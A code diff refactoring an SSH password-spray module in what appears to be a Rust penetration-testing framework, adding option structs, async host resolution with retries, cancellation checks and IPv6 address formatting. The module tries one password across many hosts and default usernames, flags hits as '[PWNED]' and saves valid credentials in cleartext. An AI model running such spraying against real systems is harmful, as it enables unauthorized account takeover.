@@ -94,7 +94,7 @@ fn bracket_bare_ipv6(target: &str) -> String {
     let trimmed = target.trim();
     if trimmed.starts_with('[') && trimmed.contains(']') {
         trimmed.to_string()
-    } else if trimmed.contains(':') && !trimmed.contains('.') {
+    } else if trimmed.contains(':') && !trimmed.contains('.') && !trimmed.contains('/') {
         format!("[{}]", trimmed)
     } else {
         trimmed.to_string()
@@ -179,18 +179,20 @@ pub(crate) struct SprayResult {
     pub password: String,
 }
 
+/// Options controlling a password spray run.
+pub(crate) struct SprayOptions {
+    pub(crate) threads: usize,
+    pub(crate) timeout_secs: u64,
+    pub(crate) stop_on_success: bool,
+}
+
 /// Try SSH authentication
 fn try_ssh_auth(
-    host: &str,
-    port: u16,
+    socket_addr: std::net::SocketAddr,
     username: &str,
     password: &str,
     timeout_secs: u64,
 ) -> Result<bool> {
-    // Resolve hostnames too — `"host:port".parse::<SocketAddr>()` only accepts
-    // IP literals, so a hostname target previously errored out and never sprayed.
-    let socket_addr = resolve_socket_addr(host, port)?;
-
     let tcp = crate::utils::blocking_tcp_connect(&socket_addr, Duration::from_secs(timeout_secs))?;
 
     tcp.set_read_timeout(Some(Duration::from_secs(timeout_secs)))?;
@@ -215,27 +217,6 @@ fn try_ssh_auth(
             } else {
                 Err(anyhow!("SSH auth transport error: {e}"))
             }
-        }
-    }
-}
-
-/// Resolve `host:port` to a `SocketAddr`, accepting both IP literals and
-/// hostnames (the latter via DNS).
-fn resolve_socket_addr(host: &str, port: u16) -> Result<std::net::SocketAddr> {
-    use std::net::ToSocketAddrs;
-    // Brackets bare IPv6 (`::1` → `[::1]:22`); a naive `{host}:{port}` is
-    // unparseable for IPv6 literals and fails DNS too.
-    let hostport = crate::utils::network::format_host_port(host, port);
-    match hostport.parse::<std::net::SocketAddr>() {
-        Ok(sa) => Ok(sa),
-        Err(parse_err) => {
-            tracing::trace!("{hostport} not an IP literal ({parse_err}); resolving via DNS");
-            let mut addrs = hostport
-                .to_socket_addrs()
-                .with_context(|| format!("resolve {hostport}"))?;
-            addrs
-                .next()
-                .ok_or_else(|| anyhow!("no addresses resolved for {hostport}"))
         }
     }
 }
@@ -309,13 +290,11 @@ pub(crate) async fn password_spray(
     targets: Vec<(String, u16)>,
     usernames: &[String],
     password: &str,
-    threads: usize,
-    timeout_secs: u64,
-    stop_on_success: bool,
+    opts: SprayOptions,
     limiter: Arc<crate::rate_limit::GlobalLimiter>,
     module_path: String,
 ) -> Vec<SprayResult> {
-    let total = targets.len() * usernames.len();
+    let total = targets.len().saturating_mul(usernames.len());
     crate::mprintln!(
         "{}",
         format!(
@@ -327,7 +306,7 @@ pub(crate) async fn password_spray(
         )
         .cyan()
     );
-    if stop_on_success {
+    if opts.stop_on_success {
         crate::mprintln!(
             "{}",
             "[*] Stop-on-success enabled: will halt after first valid credential".yellow()
@@ -339,7 +318,9 @@ pub(crate) async fn password_spray(
     // Clamp the operator-supplied concurrency: 0 would park every worker forever
     // and a value above the semaphore's ceiling would panic in `Semaphore::new`
     // (same guard `run_bruteforce` applies).
-    let threads = threads.clamp(1, Semaphore::MAX_PERMITS);
+    let threads = opts.threads.clamp(1, Semaphore::MAX_PERMITS);
+    let timeout_secs = opts.timeout_secs;
+    let stop_on_success = opts.stop_on_success;
     let semaphore = Arc::new(Semaphore::new(threads));
     let stop = Arc::new(AtomicBool::new(false));
     let success_stop = Arc::new(AtomicBool::new(false));
@@ -358,14 +339,15 @@ pub(crate) async fn password_spray(
     // spawning (the engine's pattern): spawning every (host, user) task up
     // front materializes unbounded task structs + clones for a large spray
     // even though only `threads` run at once.
+    let cancel = crate::context::cancel_token();
     let mut handles = Vec::new();
 
     'spawn: for (host, port) in targets {
-        if success_stop.load(Ordering::Relaxed) || crate::context::is_cancelled() {
+        if success_stop.load(Ordering::Relaxed) || cancel.is_cancelled() {
             break;
         }
         for user in usernames {
-            if success_stop.load(Ordering::Relaxed) || crate::context::is_cancelled() {
+            if success_stop.load(Ordering::Relaxed) || cancel.is_cancelled() {
                 break;
             }
             let permit = match semaphore.clone().acquire_owned().await {
@@ -378,6 +360,7 @@ pub(crate) async fn password_spray(
             let results = Arc::clone(&results);
             let stats = Arc::clone(&stats);
             let success_stop_clone = Arc::clone(&success_stop);
+            let cancel_task = cancel.clone();
             let limiter = Arc::clone(&limiter);
             let module_path = module_path.clone();
             let host = host.clone();
@@ -387,7 +370,7 @@ pub(crate) async fn password_spray(
             let handle: tokio::task::JoinHandle<Result<()>> = tokio::spawn(async move {
                 // Permit already held (acquired by dispatch). Re-check the
                 // stop/cancel flags now that execution actually starts.
-                if success_stop_clone.load(Ordering::Relaxed) || crate::context::is_cancelled() {
+                if success_stop_clone.load(Ordering::Relaxed) || cancel_task.is_cancelled() {
                     drop(permit);
                     return Ok(());
                 }
@@ -396,13 +379,30 @@ pub(crate) async fn password_spray(
                 let mut attempt = 0u32;
 
                 loop {
+                    if cancel_task.is_cancelled() {
+                        break;
+                    }
                     limiter.acquire(&module_path, &host).await;
-                    let host_clone = host.clone();
+                    let socket_addr =
+                        match crate::utils::network::resolve_host_port_one(&host, port).await {
+                            Ok(sa) => sa,
+                            Err(e) => {
+                                tracing::debug!("SSH target resolution error: {e}");
+                                if attempt < MAX_RETRIES {
+                                    attempt += 1;
+                                    let delay_ms = 500u64.saturating_mul(1u64 << (attempt - 1));
+                                    sleep(Duration::from_millis(delay_ms)).await;
+                                    continue;
+                                }
+                                stats.record_attempt(false, true);
+                                break;
+                            }
+                        };
                     let user_clone = user.clone();
                     let pass_clone = password.clone();
 
                     let result = spawn_blocking(move || {
-                        try_ssh_auth(&host_clone, port, &user_clone, &pass_clone, timeout_secs)
+                        try_ssh_auth(socket_addr, &user_clone, &pass_clone, timeout_secs)
                     })
                     .await;
 
@@ -417,9 +417,13 @@ pub(crate) async fn password_spray(
                             };
                             crate::mprintln!(
                                 "\r{}",
-                                format!("[PWNED] {} (password redacted) @ {}:{}", user, host, port)
-                                    .red()
-                                    .bold()
+                                format!(
+                                    "[PWNED] {} (password redacted) @ {}",
+                                    user,
+                                    crate::utils::network::format_host_port(&host, port)
+                                )
+                                .red()
+                                .bold()
                             );
                             if let Err(e) = std::io::Write::flush(&mut std::io::stdout()) {
                                 crate::meprintln!("[!] Flush error: {}", e);
@@ -530,8 +534,10 @@ fn save_results(results: &[SprayResult], path: &str) -> Result<()> {
     for result in results {
         writeln!(
             file,
-            "{}:{} @ {}:{}",
-            result.username, result.password, result.host, result.port
+            "{}:{} @ {}",
+            result.username,
+            result.password,
+            crate::utils::network::format_host_port(&result.host, result.port)
         )?;
     }
 
@@ -563,9 +569,6 @@ pub(crate) async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
 
     // Get password to spray
     let password = cfg_prompt_required("password", "Password to spray").await?;
-    if password.is_empty() {
-        return Err(anyhow!("Password is required"));
-    }
 
     // Get port
     let port: u16 = match cfg_prompt_default("ssh_port", "SSH Port", "22")
@@ -583,16 +586,6 @@ pub(crate) async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
         }
     };
 
-    // Get targets
-    let mut targets = Vec::new();
-
-    // Add initial target
-    let host = bracket_bare_ipv6(target);
-    if !host.is_empty() {
-        crate::mprintln!("{}", format!("[*] Initial target: {}", host).cyan());
-        targets.extend(parse_targets(&host, port));
-    }
-
     // Get additional targets
     let more_targets = cfg_prompt_default(
         "additional_targets",
@@ -600,84 +593,43 @@ pub(crate) async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
         "",
     )
     .await?;
-    if !more_targets.is_empty() {
-        targets.extend(parse_targets(&more_targets, port));
-    }
 
-    // Load from file?
-    if cfg_prompt_yes_no("load_targets_file", "Load targets from file?", false).await? {
-        let file_path = cfg_prompt_required("targets_file", "File path").await?;
-        if !file_path.is_empty() {
-            match load_list_from_file(&file_path) {
-                Ok(file_targets) => {
-                    crate::mprintln!(
-                        "{}",
-                        format!("[*] Loaded {} targets from file", file_targets.len()).cyan()
-                    );
-                    for t in file_targets {
-                        targets.extend(parse_targets(&t, port));
-                    }
-                }
-                Err(e) => {
-                    crate::mprintln!("{}", format!("[-] Failed to load file: {}", e).red());
-                }
+    // Load targets from file?
+    let targets_file_path =
+        if cfg_prompt_yes_no("load_targets_file", "Load targets from file?", false).await? {
+            let file_path = cfg_prompt_required("targets_file", "File path").await?;
+            if file_path.is_empty() {
+                None
+            } else {
+                Some(file_path)
             }
-        }
-    }
+        } else {
+            None
+        };
 
-    // Deduplicate targets
-    let unique: HashSet<_> = targets.into_iter().collect();
-    let targets: Vec<_> = unique.into_iter().collect();
-
-    if targets.is_empty() {
-        return Err(anyhow!("No targets specified"));
-    }
-
-    crate::mprintln!(
-        "{}",
-        format!("[*] Total unique targets: {}", targets.len()).cyan()
-    );
-
-    // Get usernames
-    let mut usernames: Vec<String> = Vec::new();
-
-    if cfg_prompt_yes_no("load_usernames_file", "Load usernames from file?", false).await? {
-        let file_path = cfg_prompt_required("username_file", "Username file path").await?;
-        if !file_path.is_empty() {
-            match load_list_from_file(&file_path) {
-                Ok(loaded) => {
-                    crate::mprintln!(
-                        "{}",
-                        format!("[*] Loaded {} usernames from file", loaded.len()).cyan()
-                    );
-                    usernames.extend(loaded);
-                }
-                Err(e) => {
-                    crate::mprintln!("{}", format!("[-] Failed to load file: {}", e).red());
-                }
+    // Load usernames from file?
+    let username_file_path =
+        if cfg_prompt_yes_no("load_usernames_file", "Load usernames from file?", false).await? {
+            let file_path = cfg_prompt_required("username_file", "Username file path").await?;
+            if file_path.is_empty() {
+                None
+            } else {
+                Some(file_path)
             }
-        }
-    }
+        } else {
+            None
+        };
 
-    // Add default usernames?
-    if usernames.is_empty()
-        || cfg_prompt_yes_no(
+    let use_default_usernames = if username_file_path.is_some() {
+        cfg_prompt_yes_no(
             "use_default_usernames",
             "Also test default usernames?",
             true,
         )
         .await?
-    {
-        for user in DEFAULT_USERNAMES {
-            if !usernames.contains(&user.to_string()) {
-                usernames.push(user.to_string());
-            }
-        }
-    }
-
-    if usernames.is_empty() {
-        return Err(anyhow!("No usernames to test"));
-    }
+    } else {
+        true
+    };
 
     // Get scan options
     let threads: usize = cfg_prompt_default(
@@ -695,7 +647,8 @@ pub(crate) async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
     )
     .await?
     .parse()
-    .unwrap_or(DEFAULT_TIMEOUT_SECS);
+    .unwrap_or(DEFAULT_TIMEOUT_SECS)
+    .clamp(1, 120);
 
     let stop_on_success =
         cfg_prompt_yes_no("stop_on_success", "Stop on first success?", false).await?;
@@ -723,6 +676,94 @@ pub(crate) async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
             None
         };
 
+    if ctx.prompt_only || ctx.is_cancelled() {
+        return Ok(ModuleOutcome::ok());
+    }
+
+    if password.is_empty() {
+        return Err(anyhow!("Password is required"));
+    }
+
+    // Build target list
+    let mut targets = Vec::new();
+
+    let host = bracket_bare_ipv6(target);
+    if !host.is_empty() {
+        crate::mprintln!("{}", format!("[*] Initial target: {}", host).cyan());
+        targets.extend(parse_targets(&host, port));
+    }
+
+    if !more_targets.is_empty() {
+        targets.extend(parse_targets(&more_targets, port));
+    }
+
+    if let Some(file_path) = targets_file_path {
+        let loaded = spawn_blocking(move || load_list_from_file(&file_path))
+            .await
+            .context("targets file loader task failed")?;
+        match loaded {
+            Ok(file_targets) => {
+                crate::mprintln!(
+                    "{}",
+                    format!("[*] Loaded {} targets from file", file_targets.len()).cyan()
+                );
+                for t in file_targets {
+                    targets.extend(parse_targets(&t, port));
+                }
+            }
+            Err(e) => {
+                crate::mprintln!("{}", format!("[-] Failed to load file: {}", e).red());
+            }
+        }
+    }
+
+    // Deduplicate targets
+    let unique: HashSet<_> = targets.into_iter().collect();
+    let targets: Vec<_> = unique.into_iter().collect();
+
+    if targets.is_empty() {
+        return Err(anyhow!("No targets specified"));
+    }
+
+    crate::mprintln!(
+        "{}",
+        format!("[*] Total unique targets: {}", targets.len()).cyan()
+    );
+
+    // Load usernames
+    let mut usernames: Vec<String> = Vec::new();
+
+    if let Some(file_path) = username_file_path {
+        let loaded = spawn_blocking(move || load_list_from_file(&file_path))
+            .await
+            .context("username file loader task failed")?;
+        match loaded {
+            Ok(loaded) => {
+                crate::mprintln!(
+                    "{}",
+                    format!("[*] Loaded {} usernames from file", loaded.len()).cyan()
+                );
+                usernames.extend(loaded);
+            }
+            Err(e) => {
+                crate::mprintln!("{}", format!("[-] Failed to load file: {}", e).red());
+            }
+        }
+    }
+
+    // Add default usernames?
+    if usernames.is_empty() || use_default_usernames {
+        for user in DEFAULT_USERNAMES {
+            if !usernames.contains(&user.to_string()) {
+                usernames.push(user.to_string());
+            }
+        }
+    }
+
+    if usernames.is_empty() {
+        return Err(anyhow!("No usernames to test"));
+    }
+
     crate::mprintln!();
 
     // Run spray
@@ -730,9 +771,11 @@ pub(crate) async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
         targets,
         &usernames,
         &password,
-        threads,
-        timeout,
-        stop_on_success,
+        SprayOptions {
+            threads,
+            timeout_secs: timeout,
+            stop_on_success,
+        },
         ctx.limiter.clone(),
         ctx.module_path.clone(),
     )
@@ -740,10 +783,18 @@ pub(crate) async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
 
     // Save results?
     if !results.is_empty()
-        && let Some(ref path) = save_path
-        && let Err(e) = save_results(&results, path)
+        && let Some(path) = save_path
     {
-        crate::mprintln!("{}", format!("[-] Failed to save: {}", e).red());
+        let results_for_save = results.clone();
+        match spawn_blocking(move || save_results(&results_for_save, &path)).await {
+            Ok(Ok(())) => {}
+            Ok(Err(e)) => {
+                crate::mprintln!("{}", format!("[-] Failed to save: {}", e).red());
+            }
+            Err(e) => {
+                crate::mprintln!("{}", format!("[-] Failed to save: {}", e).red());
+            }
+        }
     }
 
     crate::mprintln!();
@@ -758,12 +809,13 @@ pub(crate) async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
 
     let mut outcome = ModuleOutcome::ok();
     for r in &results {
+        let host_port = crate::utils::network::format_host_port(&r.host, r.port);
         outcome.findings.push(Finding {
             target: r.host.clone(),
             kind: FindingKind::Credential,
             message: format!(
-                "SSH credential valid for user '{}' on {}:{} (password redacted)",
-                r.username, r.host, r.port
+                "SSH credential valid for user '{}' on {} (password redacted)",
+                r.username, host_port
             ),
             data: Some(serde_json::json!({
                 "service": "ssh",
